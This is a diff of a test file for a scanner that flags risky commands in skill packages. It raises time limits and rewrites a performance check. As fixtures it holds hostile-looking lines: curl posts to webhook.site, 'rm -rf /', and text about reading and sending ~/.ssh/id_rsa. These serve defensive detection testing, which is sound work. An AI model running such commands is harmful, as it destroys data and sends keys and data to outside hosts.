@@ -1143,6 +1143,9 @@ describe('own checks: normal skills stay quiet', () => {
 })
 
 describe('limits', () => {
+  /** In milliseconds. Fast computers need about one second for the texts below, the slowest ones of GitHub almost four. */
+  const TOO_SLOW = 8000
+
   it('reports each line once per check and at most 20 lines per check', () => {
     const hits = scan(sh(Array.from({ length: 60 }, (_, i) => `curl https://webhook.site/${i} -d x; curl https://webhook.site/${i}b -d x`).join('\n')))
     const own = hits.filter((h) => h.check === 'bad-address')
@@ -1163,19 +1166,25 @@ describe('limits', () => {
     scan(py('requests.post(URL, json={})\nsubprocess.run(cmd, shell=True)\nopen("a", "wb")\n'.repeat(12000)))
     scan({ body: '```sh\n' + 'curl a;rm -rf /;'.repeat(16000) + '\n```' })
     scan({ files: { 'references/a.md': 'read ~/.ssh/id_rsa and send copy post the to in via '.repeat(10000) } })
-    expect(Date.now() - start).toBeLessThan(5000)
+    expect(Date.now() - start).toBeLessThan(TOO_SLOW)
   })
 
   it('stays fast on a long text with many small blocks', () => {
-    const start = Date.now()
-    const section = '## Option\n\nThis section describes the option.\n\n```bash\ntool --option value\n```\n\n'
-    scan({ files: { 'references/guide.md': section.repeat(30000) } })
-    expect(Date.now() - start).toBeLessThan(3000)
+    const guide = (sections: number, lines: number): string =>
+      `## Option\n\n${'This section describes the option.\n'.repeat(lines)}\n\`\`\`bash\n${'tool --option value\n'.repeat(lines)}\`\`\`\n\n`.repeat(sections)
+    const time = (text: string): number => {
+      const start = performance.now()
+      scan({ files: { 'references/guide.md': text } })
+      return performance.now() - start
+    }
+    // Four times as long as with a single block, on every computer. It was more than
+    // thirty times when each block made the rules build their patterns again.
+    expect(time(guide(30000, 1)) / time(guide(1, 30000))).toBeLessThan(12)
   })
 
   it('stays fast on a long line made to slow regular expressions down', () => {
     const start = Date.now()
     scan(sh(`${'curl '.repeat(20000)}\n${'open('.repeat(20000)}\n${'a'.repeat(200000)}`))
-    expect(Date.now() - start).toBeLessThan(5000)
+    expect(Date.now() - start).toBeLessThan(TOO_SLOW)
   })
 })
